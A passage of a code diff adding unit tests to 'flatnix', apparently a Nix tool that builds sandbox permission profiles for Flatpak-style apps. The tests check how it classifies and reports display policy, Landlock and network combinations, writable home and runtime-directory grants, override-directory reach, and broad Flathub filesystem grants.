+
 class X11Policy(unittest.TestCase):
     """docs/wayland-only.md 2: the policy transform over the socket classes
     of the Flathub database (section 1) and the build_permissions layer."""
@@ -2276,6 +3533,8 @@ class DisplayPolicyLayer(unittest.TestCase):
                 self.overrides = overrides or {}
                 self.nix_overrides = {}
                 self.fhs_env = None
+                self.arch = "x86_64"
+                self.scanner = D.ExecScanner()
 
             def inner_sandbox_reason(self, g):
                 return (kind, "closure") if kind else (None, None)
@@ -2292,7 +3551,7 @@ class DisplayPolicyLayer(unittest.TestCase):
         # bound cut the search), and the groups it ran for
         p.detected = []
 
-        def wayland_client(grp):
+        def wayland_client(grp, env=None):
             p.detected.append(grp)
             x11 = None
             if client == "x11":
@@ -2314,7 +3573,7 @@ class DisplayPolicyLayer(unittest.TestCase):
 
     def build(self, **kw):
         p, g = self.plan(**kw)
-        source, layers, perms, _env, ctx = p.build_permissions(g)
+        _source, layers, perms, _env, _ctx = p.build_permissions(g)
         self.detected = p.detected
         return g, layers, perms
 
@@ -2419,14 +3678,14 @@ class DisplayPolicyLayer(unittest.TestCase):
         self.assertFalse(g.x11["tcpWithHome"])
 
     def test_strict_unchanged(self):
-        g, layers, perms = self.build()
+        g, layers, _perms = self.build()
         self.assertEqual(layers, ["strict"])
         self.assertEqual(g.x11["action"], "none")
         self.assertFalse(g.x11["userGranted"])
 
     def test_per_app_key_by_pname_and_app_id(self):
         perms_x11 = ["--socket=x11"]
-        g, layers, perms = self.build(
+        g, _layers, perms = self.build(
             overrides={"fake": {"permissions": perms_x11, "x11": "flatpak"}},
             options={"x11": "deny"},
         )
@@ -2480,6 +3739,7 @@ class DisplayPolicyLayer(unittest.TestCase):
             )
             self.assertEqual(g.x11["withheldWithNetwork"], withheld, mode)
             self.assertEqual(g.x11["withNetwork"], not withheld, mode)
+            self.assertIs(g.x11["network"], True, mode)
         # no network: nothing reachable
         g, _l, _p = self.build(
             overrides={
@@ -2487,6 +3747,75 @@ class DisplayPolicyLayer(unittest.TestCase):
             }
         )
         self.assertFalse(g.x11["withheldWithNetwork"])
+        self.assertIs(g.x11["network"], False)
+
+    def test_landlock_off_network_report(self):
+        """An app with the network and landlock = off is marked in the
+        report under every X11 policy, also without X11 (security-tradeoffs.md
+        1.2); without the network or with Landlock on it is not."""
+        from flatnix_mkprofile.cli import x11_flags
+
+        def lines(perms, landlock, x11=None):
+            ov = {"replacePermissions": True, "permissions": perms, "landlock": landlock}
+            if x11 is not None:
+                ov["x11"] = x11
+            g, _l, _p = self.build(overrides={"fake": ov})
+            gd = {"x11": g.x11, "landlock": g.landlock}
+            return [ln for ln in x11_flags(gd) if "landlock = off" in ln]
+
+        net = ["--socket=wayland", "--share=network"]
+        for x11, want in (
+            ("flatpak", "CHECK: landlock = off with the network"),
+            # the policy withholds X11: the more specific line, not both
+            ("wayland-preferred", "CHECK: X11 withheld, but landlock = off"),
+            ("deny", "CHECK: X11 withheld, but landlock = off"),
+        ):
+            got = lines(net, "off", x11)
+            self.assertEqual(len(got), 1, x11)
+            self.assertTrue(got[0].startswith(want), (x11, got))
+            for ll in ("auto", "require"):
+                self.assertEqual(lines(net, ll, x11), [], (x11, ll))
+        got = lines(net + ["--socket=x11"], "off", "flatpak")
+        self.assertEqual(len(got), 1)
+        self.assertTrue(got[0].startswith("CHECK: landlock = off with the network"))
+        self.assertEqual(lines(["--socket=wayland"], "off", "flatpak"), [])
+
+    def test_conditional_network_report(self):
+        """A conditional network grant counts as the network for the report
+        whenever its condition can hold at launch (the launcher's
+        compute_allowed): `true`, `has-wayland`, `!has-wayland`, `!false`.
+        One that never holds (`false`, `!true`) does not."""
+        from flatnix_mkprofile.cli import x11_flags
+
+        def build(cond, x11):
+            perms = ["--socket=wayland", "--socket=x11", f"--share-if=network:{cond}"]
+            ov = {"replacePermissions": True, "permissions": perms, "landlock": "off", "x11": x11}
+            g, _l, _p = self.build(overrides={"fake": ov})
+            return g
+
+        def lines(g):
+            gd = {"x11": g.x11, "landlock": g.landlock}
+            return [ln for ln in x11_flags(gd) if "landlock = off" in ln]
+
+        for cond in ("true", "has-wayland", "!has-wayland", "!false"):
+            g = build(cond, "flatpak")
+            self.assertIs(g.x11["network"], True, cond)
+            self.assertIs(g.x11["withNetwork"], True, cond)
+            got = lines(g)
+            self.assertEqual(len(got), 1, (cond, got))
+            self.assertTrue(got[0].startswith("CHECK: landlock = off with the network"), got)
+            g = build(cond, "deny")
+            self.assertIs(g.x11["withheldWithNetwork"], True, cond)
+            got = lines(g)
+            self.assertEqual(len(got), 1, (cond, got))
+            self.assertTrue(got[0].startswith("CHECK: X11 withheld, but landlock = off"), got)
+        for cond in ("false", "!true"):
+            for x11 in ("flatpak", "deny"):
+                g = build(cond, x11)
+                self.assertIs(g.x11["network"], False, (cond, x11))
+                self.assertFalse(g.x11["withNetwork"], (cond, x11))
+                self.assertFalse(g.x11["withheldWithNetwork"], (cond, x11))
+                self.assertEqual(lines(g), [], (cond, x11))
 
     def test_no_toolkit_settings(self):
         """The policy adds no per-toolkit variables or arguments and no
@@ -2580,6 +3909,19 @@ class DisplayPolicyLayer(unittest.TestCase):
         self.assertIn('apps.<name>.x11 = "wayland-preferred"', line)
         # the effective policy, not only the mode
         self.assertIn('its profile gets x11 = "flatpak" instead of wayland-preferred', line)
+        # ... forced by a wrapper or the app's environment
+        for prog, who in (("bin/ppsspp", "bin/ppsspp"), (None, "the app's environment")):
+            x = {"program": prog, "setting": "SDL_VIDEODRIVER=x11"}
+            w = {"found": True, "programs": ["bin/ppsspp"], "complete": True, "x11": x}
+            line = flags("kept-x11-client", detection=w)[0]
+            self.assertTrue(
+                line.startswith(
+                    f"CHECK: X11 kept: {who} sets SDL_VIDEODRIVER=x11, which selects X11"
+                    " whatever Wayland code the app has"
+                ),
+                line,
+            )
+            self.assertIn("instead of wayland-preferred", line)
         # ... and removed without it (fail-closed)
         w = {"found": False, "programs": ["bin/a"], "complete": True, "x11": None}
         line = flags("fallback", detection=w)[0]
@@ -2615,16 +3957,63 @@ class DisplayPolicyLayer(unittest.TestCase):
         for ll in ("auto", "require", "off"):
             g = {"x11": {"mode": "deny", "action": "denied", "tcpWithHome": True}, "landlock": ll}
             self.assertTrue(any(ln.startswith("CHECK:") and "TCP" in ln for ln in x11_flags(g)), ll)
+            # the build cannot see the host: the line points at the launch-time check
+            self.assertTrue(any("the launcher warns at start" in ln for ln in x11_flags(g)), ll)
         self.assertFalse(any("TCP" in ln for ln in flags("denied", "deny")))
+        # landlock = off with the network: a CHECK whatever the X11 policy,
+        # with X11 kept or without X11 at all (security-tradeoffs.md 1.2)
+        for x in (
+            {"mode": "flatpak", "action": "none", "withNetwork": True, "network": True},
+            {"mode": "flatpak", "action": "none", "network": True},
+            {"mode": "wayland-preferred", "action": "kept-x11-only", "network": True},
+        ):
+            lines = [ln for ln in x11_flags({"x11": x, "landlock": "off"}) if "landlock" in ln]
+            self.assertEqual(len(lines), 1, x)
+            self.assertTrue(lines[0].startswith("CHECK: landlock = off with the network"), x)
+            # the signal-only line is for a working Landlock, not for off
+            self.assertFalse(
+                any("signals only" in ln for ln in x11_flags({"x11": x, "landlock": "off"}))
+            )
+            for ll in ("auto", "require"):
+                self.assertFalse(
+                    any("landlock = off" in ln for ln in x11_flags({"x11": x, "landlock": ll})),
+                    (x, ll),
+                )
         self.assertEqual(
             x11_flags(
                 {
-                    "x11": {"mode": "flatpak", "action": "none", "withNetwork": True},
-                    "landlock": "off",
+                    "x11": {
+                        "mode": "flatpak",
+                        "action": "none",
+                        "withNetwork": True,
+                        "network": True,
+                    },
+                    "landlock": "auto",
                 }
             ),
-            [],
+            ["CHECK: X11 + network: abstract-socket scoping off (Landlock scopes signals only)"],
         )
+        # without the network the sandbox has its own network namespace:
+        # host abstract sockets are out of reach, no CHECK
+        for x in (
+            {"mode": "flatpak", "action": "none", "network": False},
+            {"mode": "flatpak", "action": "none"},
+        ):
+            self.assertEqual(x11_flags({"x11": x, "landlock": "off"}), [], x)
+        # X11 withheld: only the more specific line, not both
+        for mode, action in (("deny", "denied"), ("wayland-preferred", "fallback")):
+            g = {
+                "x11": {
+                    "mode": mode,
+                    "action": action,
+                    "withheldWithNetwork": True,
+                    "network": True,
+                },
+                "landlock": "off",
+            }
+            lines = [ln for ln in x11_flags(g) if "landlock = off" in ln]
+            self.assertEqual(len(lines), 1, mode)
+            self.assertTrue(lines[0].startswith("CHECK: X11 withheld, but landlock = off"), mode)
 
 
 class UserHomeGrants(unittest.TestCase):
@@ -2648,6 +4037,10 @@ class UserHomeGrants(unittest.TestCase):
             "--filesystem=host-os",
             "--filesystem=~/gone",
             "--nofilesystem=~/gone",  # revoked again
+            "--filesystem=/home/alice/Projects",  # the home directory, spelled absolute
+            "--filesystem=/var/home/alice/.config/x",
+            "--filesystem=/root/.local/bin",
+            "--filesystem=/homework",  # not the home directory
         ]
         got = self.build({"fake": {"permissions": perms}})
         self.assertEqual(
@@ -2656,11 +4049,14 @@ class UserHomeGrants(unittest.TestCase):
                 {"grant": "~/.local/share/foo", "option": "apps.fake.permissions"},
                 {"grant": "~/.local/bin:create", "option": "apps.fake.permissions"},
                 {"grant": "xdg-documents", "option": "apps.fake.permissions"},
+                {"grant": "/home/alice/Projects", "option": "apps.fake.permissions"},
+                {"grant": "/var/home/alice/.config/x", "option": "apps.fake.permissions"},
+                {"grant": "/root/.local/bin", "option": "apps.fake.permissions"},
             ],
         )
 
     def test_home_and_host(self):
-        for fs in ("home", "~", "host", "host-root", "home/sub", "xdg-data/x"):
+        for fs in ("home", "~", "host", "host-root", "home/sub", "xdg-data/x", "/home", "/var"):
             got = self.build({"fake": {"permissions": [f"--filesystem={fs}"]}})
             self.assertEqual(len(got), 1, fs)
         self.assertEqual(self.build({"fake": {"permissions": ["--filesystem=home:ro"]}}), [])
@@ -2680,9 +4076,59 @@ class UserHomeGrants(unittest.TestCase):
             {"src": "~/shared", "mode": "rw"},
             {"src": "~/readonly", "mode": "ro"},
             {"src": "/srv/x", "mode": "rw"},
+            {"src": "/home/alice/shared", "mode": "rw"},
+            {"src": "/home/alice/readonly", "mode": "ro"},
         ]
         got = self.build({"fake": {"extraBinds": binds}})
-        self.assertEqual(got, [{"grant": "~/shared", "option": "apps.fake.extraBinds"}])
+        self.assertEqual(
+            got,
+            [
+                {"grant": "~/shared", "option": "apps.fake.extraBinds"},
+                {"grant": "/home/alice/shared", "option": "apps.fake.extraBinds"},
+            ],
+        )
+
+    def test_absolute_home_paths(self):
+        # a path under /home or /root is in some user's home directory,
+        # whoever's it is; /homework is not, nor is a read-only grant
+        perms = [
+            "--filesystem=/home/alice/.local/bin",
+            "--filesystem=/home//bob/./x:create",
+            "--filesystem=/root/.bashrc",
+            "--filesystem=/home",
+            "--filesystem=/home/alice/ro:ro",
+            "--filesystem=/homework",
+            "--filesystem=/rootfs",
+        ]
+        got = self.build({"fake": {"permissions": perms}})
+        self.assertEqual(
+            [x["grant"] for x in got],
+            ["/home/alice/.local/bin", "/home/bob/x:create", "/root/.bashrc", "/home"],
+        )
+        self.assertTrue(C.home_filesystem("/home/alice"))
+        self.assertTrue(C.home_filesystem("/root"))
+        self.assertFalse(C.home_filesystem("/homework"))
+        self.assertFalse(C.home_filesystem("/srv/home"))
+        # /var/home/<user> (systems where /home links there), and the
+        # directories that contain home directories
+        self.assertTrue(C.home_filesystem("/var/home/alice/x"))
+        self.assertTrue(C.home_filesystem("/var/home"))
+        self.assertTrue(C.home_filesystem("/var"))
+        self.assertFalse(C.home_filesystem("/var/lib"))
+        binds = [
+            {"src": "/home/alice/x", "mode": "rw"},
+            {"src": "/home/alice/ro", "mode": "ro"},
+            {"src": "/homework", "mode": "rw"},
+            {"src": "/root/y", "dest": "/srv/y", "mode": "rw"},
+        ]
+        got = self.build({"fake": {"extraBinds": binds}})
+        self.assertEqual(
+            got,
+            [
+                {"grant": "/home/alice/x", "option": "apps.fake.extraBinds"},
+                {"grant": "/root/y", "option": "apps.fake.extraBinds"},
+            ],
+        )
 
     def test_report_check(self):
         from flatnix_mkprofile.cli import _row_lines, user_home_check
@@ -2712,6 +4158,362 @@ class UserHomeGrants(unittest.TestCase):
         # an unwrapped group has no sandbox to share from
         r["groups"] = [g | {"passthrough": "excluded"}]
         self.assertNotIn("writable home grant", "\n".join(_row_lines(r)))
+
+
+class RuntimeOverridePlanters(unittest.TestCase):
+    """security-tradeoffs.md 4.7: with runtimeOverrides on, the report says
+    that launch-time files can grant past it, and lists the wrapped apps
+    whose writable grants reach $XDG_DATA_HOME/flatnix/overrides (they can
+    plant such a file)."""
+
+    NOTE = (
+        "NOTE: runtimeOverrides is on: files in /etc/flatnix/overrides and"
+        " $XDG_DATA_HOME/flatnix/overrides (~/.local/share/flatnix/overrides) can grant"
+        " at launch, including grants flatnix never takes from Flathub"
+        " (security-tradeoffs.md 4.3); this report shows the build-time permissions:"
+        " check an app's effective ones with flatnix-run --show-permissions <appId>"
+    )
+
+    def build(self, overrides):
+        p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+        p.build_permissions(g)
+        return g.override_dir_grants
+
+    def test_grants_that_reach_the_directory(self):
+        for fs in (
+            "home",
+            "host",
+            "host-root",
+            "xdg-data",
+            "~/.local",
+            "~/.local/share",
+            "xdg-data/flatnix",
+            "~/.local/share/flatnix/overrides",
+            "home:create",
+            # absolute spellings of the home directory and the paths above it
+            "/home",
+            "/home/alice",
+            "/home/alice/.local",
+            "/home/alice/.local/share",
+            "/home/alice/.local/share/flatnix/overrides",
+            "/var/home/alice/.local/share",
+            "/var",
+            "/var/home",
+            "/root",
+            "/root/.local/share/flatnix",
+        ):
+            got = self.build({"fake": {"permissions": [f"--filesystem={fs}"]}})
+            self.assertEqual(got, [fs], fs)
+        # spelled with "//", "/./" or a trailing "/": the canonical path
+        got = self.build({"fake": {"permissions": ["--filesystem=/home//alice/./.local/"]}})
+        self.assertEqual(got, ["/home/alice/.local"])
+        for fs in (
+            "home:ro",
+            "xdg-data:ro",
+            "xdg-data/foo",
+            "xdg-data/flatnix-other",
+            "xdg-data/flatnix/overrides/x",
+            "xdg-config",
+            "xdg-documents",
+            "~/.local/bin",
+            "host-os",
+            "/srv/data",
+            "/home:ro",
+            "/home/alice/Documents",
+            "/home/alice/.local/share/foo",
+            "/home/alice/.local/bin",
+            "/homework",
+            "/var/lib",
+            "/root/.config",
+        ):
+            self.assertEqual(self.build({"fake": {"permissions": [f"--filesystem={fs}"]}}), [], fs)
+        binds = [
+            {"src": "~/.local/share", "mode": "rw"},
+            {"src": "~/.local", "mode": "ro"},
+            {"src": "~/Documents", "mode": "rw"},
+            {"src": "/home", "mode": "rw"},
+            {"src": "/home/alice/.local", "mode": "rw"},
+            {"src": "/home/alice/.local/share", "mode": "ro"},
+            {"src": "/home/alice/Music", "mode": "rw"},
+        ]
+        self.assertEqual(
+            self.build({"fake": {"extraBinds": binds}}),
+            ["~/.local/share", "/home", "/home/alice/.local"],
+        )
+        # revoked again by a later entry
+        self.assertEqual(
+            self.build(
+                {
+                    "org.example.Fake": {"permissions": ["--filesystem=xdg-data"]},
+                    "fake": {"permissions": ["--filesystem=xdg-data:ro"]},
+                }
+            ),
+            [],
+        )
+
+    def test_report_lines(self):
+        from flatnix_mkprofile.cli import runtime_override_lines
+
+        def row(pkg, decision="wrapped", **g):
+            return {
+                "package": pkg,
+                "pname": pkg.split("-")[0],
+                "decision": decision,
+                "groups": [{"appId": "org.example." + pkg.split("-")[0], **g}],
+            }
+
+        rows = [
+            row("planter-1", overrideDirGrants=["home", "~/.local/share"]),
+            row("narrow-1", overrideDirGrants=[]),
+            row("excluded-1", overrideDirGrants=["home"], passthrough="excluded"),
+            # not sandboxed: nothing to plant from, whatever its grants
+            row("plain-1", decision="not-wrapped", overrideDirGrants=["home"]),
+        ]
+        self.assertEqual(runtime_override_lines(False, rows), [])
+        self.assertEqual(runtime_override_lines(None, rows), [])
+        lines = runtime_override_lines(True, rows)
+        self.assertEqual(lines[0], self.NOTE)
+        self.assertIn(
+            "    {:<40} {:<40} {}".format("planter", "org.example.planter", "home ~/.local/share"),
+            lines,
+        )
+        text = "\n".join(lines)
+        self.assertIn("can write $XDG_DATA_HOME/flatnix/overrides", text)
+        for other in ("narrow", "excluded", "plain"):
+            self.assertNotIn(other, text)
+        # on, and no app can plant a file: the NOTE alone
+        self.assertEqual(runtime_override_lines(True, rows[1:]), [self.NOTE])
+
+    def test_report(self):
+        from flatnix_mkprofile.cli import cmd_report
+
+        def run(flag):
+            with tempfile.TemporaryDirectory() as d:
+                out = os.path.join(d, "out")
+                attrs = os.path.join(d, "attrs.json")
+                flatnix = {"report": [], "spawn": None, "database": None, "sections": []}
+                if flag is not None:
+                    flatnix["runtimeOverrides"] = flag
+                with open(attrs, "w", encoding="utf-8") as f:
+                    json.dump({"flatnix": flatnix, "outputs": {"out": out}}, f)
+                with mock.patch.dict(os.environ, {"NIX_ATTRS_JSON_FILE": attrs}):
+                    cmd_report([])
+                with open(os.path.join(out, "report.txt"), encoding="utf-8") as f:
+                    txt = f.read()
+                with open(os.path.join(out, "report.json"), encoding="utf-8") as f:
+                    rep = json.load(f)
+                return txt, rep
+
+        txt, rep = run(True)
+        self.assertEqual(report_entries(txt)[0], self.NOTE)
+        self.assertIs(rep["runtimeOverrides"], True)
+        for flag in (False, None):
+            txt, rep = run(flag)
+            self.assertNotIn("runtimeOverrides", txt, flag)
+            self.assertIs(rep["runtimeOverrides"], False, flag)
+
+
+class BroadGrantsCheck(unittest.TestCase):
+    """broadGrantsCheck = "error" (docs/security-tradeoffs.md 4.2): a broad
+    filesystem grant of the Flathub entry that survives the apps.<name>
+    layers and that no apps.<name>.acknowledgedBroadGrants lists stops the
+    build. It runs after build-time app ID resolution, so it also sees apps
+    that only their metainfo, desktop file or binary identifies."""
+
+    class DB:
+        arch = "x86_64"
+
+        def __init__(self, filesystems):
+            self.filesystems = filesystems
+
+        def entry(self, app_id):
+            return {"context": {"filesystems": self.filesystems, "sockets": ["wayland"]}}
+
+    def build(self, check=None, overrides=None, eol=None, filesystems=None, pname="fake"):
+        p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+        if check is not None:
+            p.spec["broadGrantsCheck"] = check
+        p.group_pname = lambda _g: pname
+        p.db = self.DB(filesystems or ["home", "xdg-download"])
+        # identified at build time (metainfo), not by a curated alias
+        g.res = {"matched": True, "method": "metainfo", "eolRebasedFrom": eol}
+        p.build_permissions(g)
+        return g.broad_grants
+
+    def fails(self, **kw):
+        with self.assertRaises(W.BuildError) as e:
+            self.build(**kw)
+        return str(e.exception)
+
+    def test_off(self):
+        # the default, and the explicit value: listed, never an error
+        self.assertEqual(self.build(), ["home"])
+        self.assertEqual(self.build("off"), ["home"])
+
+    def test_error_fails(self):
+        msg = self.fails(check="error")
+        self.assertIn("fake-1.0", msg)
+        self.assertIn("org.example.Fake", msg)
+        self.assertIn("broad Flathub filesystem grant home,", msg)
+        self.assertIn('apps.fake.permissions = [ "--nofilesystem=home" ];', msg)
+        self.assertIn('apps.fake.acknowledgedBroadGrants = [ "home" ];', msg)
+
+    def test_acknowledged_by_app_id(self):
+        ack = {"org.example.Fake": {"acknowledgedBroadGrants": ["home"]}}
+        self.assertEqual(self.build("error", ack), ["home"])
+
+    def test_acknowledged_by_pname(self):
+        ack = {"fake": {"acknowledgedBroadGrants": ["home"]}}
+        self.assertEqual(self.build("error", ack), ["home"])
+        # another grant's acknowledgement does not cover it
+        self.fails(check="error", overrides={"fake": {"acknowledgedBroadGrants": ["host"]}})
+
+    def test_narrowed(self):
+        narrow = ["--nofilesystem=home", "--filesystem=xdg-documents"]
+        self.assertEqual(self.build("error", {"fake": {"permissions": narrow}}), [])
+        # revoking host leaves the separate home grant in place
+        msg = self.fails(
+            check="error", overrides={"fake": {"permissions": ["--nofilesystem=host"]}}
+        )
+        self.assertIn("grant home,", msg)
+        reset = ["--nofilesystem=host:reset", "--filesystem=xdg-download"]
+        self.assertEqual(self.build("error", {"fake": {"permissions": reset}}), [])
+
+    def test_read_only_still_broad(self):
+        ro = {"permissions": ["--filesystem=home:ro"]}
+        msg = self.fails(check="error", overrides={"fake": ro})
+        self.assertIn("grant home:ro,", msg)
+        self.assertIn('acknowledgedBroadGrants = [ "home:ro" ];', msg)
+        self.assertEqual(
+            self.build("error", {"fake": ro | {"acknowledgedBroadGrants": ["home:ro"]}}),
+            ["home:ro"],
+        )
+        # a read-only acknowledgement does not cover the writable grant
+        self.fails(check="error", overrides={"fake": {"acknowledgedBroadGrants": ["home:ro"]}})
+
+    def test_eol_rebased_hint(self):
+        ack = {"org.old.Fake": {"acknowledgedBroadGrants": ["home"]}}
+        msg = self.fails(check="error", overrides=ack, eol="org.old.Fake")
+        self.assertIn("renamed from org.old.Fake", msg)
+        self.assertIn("apps.fake.acknowledgedBroadGrants", msg)
+
+    def test_other_package_app_keyed_by_app_id(self):
+        # an app of another package (a launcher's target): the app ID key,
+        # which reaches every wrapper
+        p, g = DisplayPolicyLayer.plan(self)
+        g.owners = {"/nix/store/0000000000000000000000000000000-other-1.0"}
+        p.spec["broadGrantsCheck"] = "error"
+        p.db = self.DB(["home", "xdg-download"])
+        g.res = {"matched": True, "method": "desktop", "eolRebasedFrom": None}
+        with self.assertRaises(W.BuildError) as e:
+            p.build_permissions(g)
+        self.assertIn(
+            'apps."org.example.Fake".acknowledgedBroadGrants = [ "home" ];', str(e.exception)
+        )
+
+    def test_user_grant_and_strict_profile(self):
+        # a broad grant the user adds is the user's choice, as is one of
+        # the strict profile's apps
+        p, g = DisplayPolicyLayer.plan(
+            self, overrides={"fake": {"permissions": ["--filesystem=host"]}}
+        )
+        p.spec["broadGrantsCheck"] = "error"
+        p.build_permissions(g)
+        self.assertEqual(g.broad_grants, [])
+
+    def test_acknowledgements_add_up(self):
+        # the entries of every key that matches the app add up: one grant
+        # acknowledged by app ID, the other by package name
+        acks = {
+            "org.example.Fake": {"acknowledgedBroadGrants": ["home"]},
+            "fake": {"acknowledgedBroadGrants": ["host"]},
+        }
+        self.assertEqual(
+            sorted(self.build("error", acks, filesystems=["home", "host"])), ["home", "host"]
+        )
+        # either one alone leaves the other grant unacknowledged
+        for key, missing in (("org.example.Fake", "host"), ("fake", "home")):
+            msg = self.fails(
+                check="error", overrides={key: acks[key]}, filesystems=["home", "host"]
+            )
+            self.assertIn(f"broad Flathub filesystem grant {missing},", msg)
+
+    def test_every_missing_grant_in_one_error(self):
+        # one rebuild shows every grant to decide on, not one at a time
+        msg = self.fails(check="error", filesystems=["home", "host", "xdg-config"])
+        self.assertIn("broad Flathub filesystem grants home host xdg-config,", msg)
+        self.assertIn(
+            'apps.fake.permissions = [ "--nofilesystem=home" "--nofilesystem=host"'
+            ' "--nofilesystem=xdg-config" ];',
+            msg,
+        )
+        self.assertIn('apps.fake.acknowledgedBroadGrants = [ "home" "host" "xdg-config" ];', msg)
+        # an acknowledged one is left out of the list
+        msg = self.fails(
+            check="error",
+            overrides={"fake": {"acknowledgedBroadGrants": ["host"]}},
+            filesystems=["home", "host"],
+        )
+        self.assertIn("broad Flathub filesystem grant home,", msg)
+        self.assertIn('acknowledgedBroadGrants = [ "home" ];', msg)
+
+    def test_nix_keyword_key_quoted(self):
+        # the suggested lines must parse: a package name that is a Nix
+        # keyword is quoted like one with other characters
+        for pname in ("with", "assert", "inherit", "or", "let", "in", "rec", "if"):
+            msg = self.fails(check="error", pname=pname)
+            self.assertIn(f'apps."{pname}".acknowledgedBroadGrants = [ "home" ];', msg)
+        msg = self.fails(check="error", pname="within")
+        self.assertIn('apps.within.acknowledgedBroadGrants = [ "home" ];', msg)
+
+    def test_report_keeps_classification(self):
+        # the report lists a package whose build the check stops as an
+        # error, and keeps its groups, so that its NOTE and CHECK lines and
+        # its broadGrants entry stay in the report next to the error
+        from flatnix_mkprofile import cli
+
+        def classify(spec, graph=None):
+            if spec.get("other"):
+                raise W.BuildError("some other error")
+            grants = self.build(spec.get("broadGrantsCheck"))
+            group = {
+                "appId": "org.example.Fake",
+                "method": "metainfo",
+                "source": "flathub",
+                "broadGrants": grants,
+                "userHomeGrants": [{"grant": "~/.config/fake", "option": "apps.fake.permissions"}],
+            }
+            return {"decision": "wrapped", "reason": "gui", "groups": [group], "unwrappedBins": []}
+
+        old = cli.classify_spec
+        cli.classify_spec = classify
+        try:
+            row = cli._report_row(
+                {"name": "fake-1.0", "pname": "fake", "spec": {"broadGrantsCheck": "error"}}
+            )
+            other = cli._report_row({"name": "fake-1.0", "pname": "fake", "spec": {"other": 1}})
+        finally:
+            cli.classify_spec = old
+        self.assertEqual(row["decision"], "error")
+        self.assertIn('apps.fake.acknowledgedBroadGrants = [ "home" ];', row["reason"])
+        self.assertEqual(row["classified"], "wrapped")
+        self.assertEqual(row["groups"][0]["broadGrants"], ["home"])
+        text = "\n".join(cli._row_lines(row))
+        self.assertIn("fake-1.0", text.splitlines()[0])
+        self.assertIn("error", text.splitlines()[0])
+        self.assertIn("NOTE: write access to your home (home):", text)
+        self.assertIn("writable home grant", text)
+        # any other build error: the row as before, without groups
+        self.assertEqual(other["decision"], "error")
+        self.assertEqual(other["groups"], [])
+        self.assertNotIn("classified", other)
+
+    def test_invalid_values(self):
+        msg = self.fails(check="warn")
+        self.assertIn("broadGrantsCheck: 'warn' is not one of off, error", msg)
+        msg = self.fails(overrides={"fake": {"acknowledgedBroadGrants": ["xdg-documents"]}})
+        self.assertIn("apps.fake.acknowledgedBroadGrants", msg)
+        self.fails(overrides={"fake": {"acknowledgedBroadGrants": ["home:create"]}})
 
 
 class RuntimeDirGrants(unittest.TestCase):
@@ -2759,6 +4561,97 @@ class RuntimeDirGrants(unittest.TestCase):
             ],
         )
 
+    def test_host_grants(self):
+        # host and host-root bind / at /run/host/root, the runtime
+        # directory included: read-only ones count too; host-os and
+        # host-etc carry no /run
+        perms = [
+            "--filesystem=host:ro",
+            "--filesystem=host-root:ro",
+            "--filesystem=host-os:ro",
+            "--filesystem=host-etc",
+        ]
+        got = self.build({"fake": {"permissions": perms}})
+        self.assertEqual(
+            got,
+            [
+                {"grant": "host:ro", "option": "apps.fake.permissions"},
+                {"grant": "host-root:ro", "option": "apps.fake.permissions"},
+            ],
+        )
+        for fs in ("host", "host-root"):
+            self.assertTrue(C.runtime_dir_filesystem(fs), fs)
+        for fs in ("host-os", "host-etc", "home", "hostx"):
+            self.assertFalse(C.runtime_dir_filesystem(fs), fs)
+        # a writable host grant is a writable home grant as well
+        p, g = DisplayPolicyLayer.plan(
+            self, overrides={"fake": {"permissions": ["--filesystem=host"]}}
+        )
+        p.build_permissions(g)
+        self.assertEqual([x["grant"] for x in g.runtime_dir_grants], ["host"])
+        self.assertEqual([x["grant"] for x in g.user_home_grants], ["host"])
+
+    def test_compositor_ipc_regrant(self):
+        # Flathub's grant of Hyprland's IPC socket is dropped
+        # (security-tradeoffs.md 4.3); the user's own grant is applied and
+        # gets a CHECK of its own
+        from types import SimpleNamespace
+
+        from flatnix_mkprofile.cli import _row_lines, compositor_ipc_check, runtime_dir_check
+
+        entry = {"context": {"filesystems": ["xdg-run/hypr:ro", "xdg-run/pipewire-0"]}}
+        for overrides, kept in (
+            (None, False),
+            ({"fake": {"permissions": ["--filesystem=xdg-run/hypr"]}}, True),
+        ):
+            p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+            g.res = {"matched": True, "method": "flathub"}
+            p.db = SimpleNamespace(entry=lambda _id: entry, arch="x86_64")
+            _s, _l, perms, _e, _c = p.build_permissions(g)
+            fss = perms["context"]["filesystems"]
+            self.assertEqual("xdg-run/hypr" in fss, kept, fss)
+            self.assertNotIn("xdg-run/hypr:ro", fss)
+            self.assertIn("xdg-run/pipewire-0", fss)
+            d = [x for x in g.dropped if x["value"] == "xdg-run/hypr:ro"]
+            self.assertEqual(len(d), 1, g.dropped)
+            self.assertIn("compositor IPC socket", d[0]["reason"])
+            self.assertEqual(
+                g.runtime_dir_grants,
+                [{"grant": "xdg-run/hypr", "option": "apps.fake.permissions"}] if kept else [],
+            )
+        self.assertIsNone(compositor_ipc_check([]))
+        grants = [
+            {"grant": "xdg-run/hypr", "option": "apps.fake.permissions"},
+            {"grant": "$XDG_RUNTIME_DIR/sway-ipc.1000.7.sock", "option": "apps.fake.extraBinds"},
+            # the mode suffix does not hide the socket
+            {"grant": "xdg-run/hypr:ro", "option": "apps.fake.permissions"},
+            {"grant": "xdg-run/i3:rw", "option": "apps.fake.permissions"},
+            {"grant": "xdg-run/example:ro", "option": "apps.fake.permissions"},
+        ]
+        line = compositor_ipc_check(grants)
+        self.assertEqual(
+            line,
+            "CHECK: compositor IPC socket: runs programs outside any sandbox; added by"
+            " apps.fake.extraBinds ($XDG_RUNTIME_DIR/sway-ipc.1000.7.sock);"
+            " apps.fake.permissions (xdg-run/hypr xdg-run/hypr:ro xdg-run/i3:rw);"
+            " see docs/configuration.md, Sharing data with unsandboxed programs",
+        )
+        # the generic line names the others only
+        self.assertIn("(xdg-run/example:ro)", runtime_dir_check(grants))
+        self.assertNotIn("hypr", runtime_dir_check(grants))
+        self.assertNotIn("i3", runtime_dir_check(grants))
+        self.assertIsNone(runtime_dir_check(grants[:4]))
+        g = {
+            "appId": "org.example.Fake",
+            "method": "own-id",
+            "source": "flathub",
+            "runtimeDirGrants": grants,
+        }
+        r = {"package": "fake-1.0", "decision": "wrapped", "reason": None, "groups": [g]}
+        self.assertIn(line, "\n".join(_row_lines(r)))
+        r["groups"] = [g | {"passthrough": "excluded"}]
+        self.assertNotIn("compositor IPC socket", "\n".join(_row_lines(r)))
+
     def test_report_check(self):
         from flatnix_mkprofile.cli import _row_lines, runtime_dir_check
 
@@ -2782,6 +4675,118 @@ class RuntimeDirGrants(unittest.TestCase):
